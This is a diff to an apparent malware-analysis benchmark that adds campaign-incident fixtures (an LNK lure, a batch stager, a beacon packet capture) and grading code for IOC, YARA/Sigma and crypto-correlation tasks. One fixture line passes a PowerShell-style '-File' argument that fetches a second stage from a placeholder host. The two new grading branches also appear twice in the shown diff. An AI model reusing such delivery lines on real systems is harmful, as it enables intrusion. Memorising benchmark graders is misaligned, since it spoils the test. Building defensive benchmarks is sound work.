@@ -10,6 +10,7 @@ from ._models import BENCH_SCHEMA, BenchTask
 from ._task_catalog import BENCH_TASK_MAP, BENCH_TASKS
 from .fixtures import (
     build_apk_fixture,
+    build_campaign_pcapng_fixture,
     build_electron_asar_fixture,
     build_elf64_fixture,
     build_firmware_image_fixture,
@@ -108,6 +109,11 @@ def materialize_benchmark_workspace(root_dir: Path, task_ids: list[str] | None =
         "samples/bench_invoice.docm": build_ooxml_maldoc_fixture(),
         "samples/bench_stager.bat": build_script_stager_fixture(),
         "samples/bench_dotnet_ecma335.exe": build_pe_dotnet_ecma335_fixture(),
+        "samples/campaign_incident/lure.lnk": build_lnk_delivery_fixture(
+            args_text="-NoProfile -File https://stage2.example.invalid/sync/manifest.json"
+        ),
+        "samples/campaign_incident/stage1.bat": build_script_stager_fixture(),
+        "samples/campaign_incident/beacon.pcapng": build_campaign_pcapng_fixture(),
     }
 
     written: dict[str, Path] = {}
@@ -413,6 +419,34 @@ def grade_task_answer(task: BenchTask, submission: dict[str, Any]) -> dict[str, 
         _check("obfuscators", all(x in obfs for x in gt["required_obfuscators"]))
         _check("kb_routing", gt["expected_kb_id"] in _norm_str_list(ans.get("kb_top3"))[:3])
 
+    elif tid == "campaign_multi_artifact_correlation":
+        cnt = ans.get("artifacts_analyzed")
+        _check("artifacts_analyzed", _is_int(cnt) and cnt == gt["artifacts_analyzed"])
+        adaps = set(_norm_str_list(ans.get("adapters_used")))
+        _check("adapters_used", all(x in adaps for x in gt["required_adapters"]))
+        sdom = {x.lower() for x in _norm_str_list(ans.get("shared_domains"))}
+        _check("shared_domains", all(x.lower() in sdom for x in gt["required_shared_domains"]))
+        sips = set(_norm_str_list(ans.get("shared_ips")))
+        _check("shared_ips", all(x in sips for x in gt["required_shared_ips"]))
+        slol = {x.lower() for x in _norm_str_list(ans.get("shared_lolbins"))}
+        _check("shared_lolbins", all(x.lower() in slol for x in gt["required_shared_lolbins"]))
+        pcnt = ans.get("related_pair_count")
+        _check("related_pair_count", _is_int(pcnt) and pcnt >= gt["min_related_pair_count"])
+        _check("yara_valid", ans.get("yara_valid") is True)
+        _check("sigma_valid", ans.get("sigma_valid") is True)
+        _check("kb_routing", gt["expected_kb_id"] in _norm_str_list(ans.get("kb_top3"))[:3])
+
+    elif tid == "artifact_direct_ioc_and_crypto_cli":
+        iurls = set(_norm_str_list(ans.get("ioc_urls")))
+        _check("ioc_urls", all(x in iurls for x in gt["required_ioc_urls"]))
+        iimps = set(_norm_str_list(ans.get("ioc_imports")))
+        _check("ioc_imports", all(x in iimps for x in gt["required_ioc_imports"]))
+        _check("yara_valid", ans.get("yara_valid") is True)
+        _check("sigma_valid", ans.get("sigma_valid") is True)
+        _check("crypto_algorithm", str(ans.get("crypto_algorithm") or "").lower() == gt["crypto_algorithm"])
+        _check("crypto_digest_hex", str(ans.get("crypto_digest_hex") or "").lower() == gt["crypto_digest_hex"])
+        _check("replay_verified", ans.get("replay_verified") is True)
+
     elif tid == "pe_delay_import_nb10_triage":
         _check("is_pe", ans.get("is_pe") is gt["is_pe"])
         _check("import_count", _is_int(ans.get("import_count")) and ans.get("import_count") == gt["import_count"])
@@ -489,6 +523,34 @@ def grade_task_answer(task: BenchTask, submission: dict[str, Any]) -> dict[str, 
         obfs = set(_norm_str_list(ans.get("obfuscators")))
         _check("obfuscators", all(x in obfs for x in gt["required_obfuscators"]))
         _check("kb_routing", gt["expected_kb_id"] in _norm_str_list(ans.get("kb_top3"))[:3])
+
+    elif tid == "campaign_multi_artifact_correlation":
+        cnt = ans.get("artifacts_analyzed")
+        _check("artifacts_analyzed", _is_int(cnt) and cnt == gt["artifacts_analyzed"])
+        adaps = set(_norm_str_list(ans.get("adapters_used")))
+        _check("adapters_used", all(x in adaps for x in gt["required_adapters"]))
+        sdom = {x.lower() for x in _norm_str_list(ans.get("shared_domains"))}
+        _check("shared_domains", all(x.lower() in sdom for x in gt["required_shared_domains"]))
+        sips = set(_norm_str_list(ans.get("shared_ips")))
+        _check("shared_ips", all(x in sips for x in gt["required_shared_ips"]))
+        slol = {x.lower() for x in _norm_str_list(ans.get("shared_lolbins"))}
+        _check("shared_lolbins", all(x.lower() in slol for x in gt["required_shared_lolbins"]))
+        pcnt = ans.get("related_pair_count")
+        _check("related_pair_count", _is_int(pcnt) and pcnt >= gt["min_related_pair_count"])
+        _check("yara_valid", ans.get("yara_valid") is True)
+        _check("sigma_valid", ans.get("sigma_valid") is True)
+        _check("kb_routing", gt["expected_kb_id"] in _norm_str_list(ans.get("kb_top3"))[:3])
+
+    elif tid == "artifact_direct_ioc_and_crypto_cli":
+        iurls = set(_norm_str_list(ans.get("ioc_urls")))
+        _check("ioc_urls", all(x in iurls for x in gt["required_ioc_urls"]))
+        iimps = set(_norm_str_list(ans.get("ioc_imports")))
+        _check("ioc_imports", all(x in iimps for x in gt["required_ioc_imports"]))
+        _check("yara_valid", ans.get("yara_valid") is True)
+        _check("sigma_valid", ans.get("sigma_valid") is True)
+        _check("crypto_algorithm", str(ans.get("crypto_algorithm") or "").lower() == gt["crypto_algorithm"])
+        _check("crypto_digest_hex", str(ans.get("crypto_digest_hex") or "").lower() == gt["crypto_digest_hex"])
+        _check("replay_verified", ans.get("replay_verified") is True)
 
     passed_checks = sum(1 for c in checks if c["passed"])
     total_checks = len(checks)
